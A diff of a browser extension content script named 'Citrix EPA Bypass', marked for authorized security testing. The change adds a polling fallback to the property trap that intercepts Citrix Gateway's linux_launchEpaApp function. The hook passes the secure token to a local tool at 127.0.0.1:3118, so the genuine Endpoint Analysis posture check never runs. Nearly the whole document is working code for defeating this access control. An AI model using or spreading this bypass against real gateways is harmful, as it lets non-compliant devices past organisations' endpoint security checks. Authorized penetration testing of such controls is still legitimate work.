@@ -1,12 +1,15 @@
 // Citrix EPA Bypass - Content Script (runs in MAIN world at document_start)
-// Uses Object.defineProperty trap to hook linux_launchEpaApp the instant
-// nsg-epa.js defines it — eliminates the polling race condition.
+// Uses property trap + polling fallback to hook linux_launchEpaApp.
+// Function declarations bypass Object.defineProperty setters, so we
+// also poll to detect and re-wrap after nsg-epa.js loads.
 // For authorized security testing only.
 
 (function () {
   "use strict";
 
   var EPA_SERVER = "http://127.0.0.1:3118";
+  var _hooked = false;
+
   var log = function () {
     var args = ["[EPA-Bypass]"];
     for (var i = 0; i < arguments.length; i++) args.push(arguments[i]);
@@ -43,7 +46,6 @@
       "&t=" +
       Math.random();
 
-    // Start pluginResults polling for EPA-as-factor
     if (secureToken) {
       try {
         if (
@@ -56,7 +58,6 @@
       } catch (e) {}
     }
 
-    // Start localhost channel for regular PreAuth EPA
     try {
       if (
         typeof util !== "undefined" &&
@@ -72,37 +73,82 @@
     } catch (e) {}
   }
 
-  // --- Property trap: hook the function the instant nsg-epa.js defines it ---
+  function makeHook(origFn) {
+    var hook = function hookedLaunchEpa(secureToken, correlationId) {
+      log(
+        "Intercepted linux_launchEpaApp",
+        secureToken ? "token=" + secureToken.length + "chars" : "no-token"
+      );
+      launchViaTool(secureToken, correlationId);
+    };
+    hook._epaBypass = true;
+    return hook;
+  }
+
+  // --- Strategy 1: Property trap (catches assignments like `window.x = fn`) ---
 
   var _origLaunch = undefined;
   var _hookedLaunch = undefined;
 
-  Object.defineProperty(window, "linux_launchEpaApp", {
-    configurable: true,
-    enumerable: true,
-    get: function () {
-      return _hookedLaunch || _origLaunch;
-    },
-    set: function (fn) {
-      if (typeof fn === "function" && fn !== _hookedLaunch) {
-        log("Trapped linux_launchEpaApp definition");
-        _origLaunch = fn;
-        _hookedLaunch = function hookedLaunchEpa(secureToken, correlationId) {
-          log(
-            "Intercepted linux_launchEpaApp",
-            secureToken
-              ? "token=" + secureToken.length + "chars"
-              : "no-token"
-          );
-          launchViaTool(secureToken, correlationId);
-        };
-      } else {
-        _origLaunch = fn;
-      }
-    },
-  });
+  try {
+    Object.defineProperty(window, "linux_launchEpaApp", {
+      configurable: true,
+      enumerable: true,
+      get: function () {
+        return _hookedLaunch || _origLaunch;
+      },
+      set: function (fn) {
+        if (typeof fn === "function" && !fn._epaBypass) {
+          log("Trapped linux_launchEpaApp assignment");
+          _origLaunch = fn;
+          _hookedLaunch = makeHook(fn);
+          _hooked = true;
+        } else {
+          _origLaunch = fn;
+        }
+      },
+    });
+    log("Property trap installed");
+  } catch (e) {
+    log("Property trap failed:", e.message);
+  }
 
-  log("Property trap installed for linux_launchEpaApp");
+  // --- Strategy 2: Polling fallback (catches function declarations) ---
+  // Function declarations (`function foo(){}`) overwrite the accessor
+  // with a data property, bypassing our setter. Poll to detect this.
+
+  var pollId = setInterval(function () {
+    if (_hooked) return;
+
+    var desc = Object.getOwnPropertyDescriptor(window, "linux_launchEpaApp");
+    if (!desc) return;
+
+    // If it's a data property with a function value, the declaration overwrote our trap
+    if (desc.value && typeof desc.value === "function" && !desc.value._epaBypass) {
+      log("Detected function declaration override, re-wrapping");
+      var orig = desc.value;
+      var hook = makeHook(orig);
+      try {
+        Object.defineProperty(window, "linux_launchEpaApp", {
+          configurable: true,
+          enumerable: true,
+          writable: true,
+          value: hook,
+        });
+      } catch (e) {
+        // Fallback: direct assignment
+        window.linux_launchEpaApp = hook;
+      }
+      _hooked = true;
+      log("Hook installed via polling fallback");
+    }
+  }, 50);
+
+  // Stop polling after 60 seconds
+  setTimeout(function () {
+    if (!_hooked) log("Warning: linux_launchEpaApp never found");
+    clearInterval(pollId);
+  }, 60000);
 
   // --- Also intercept iframe.src = "nsgcepa://..." (Firefox codepath) ---
 
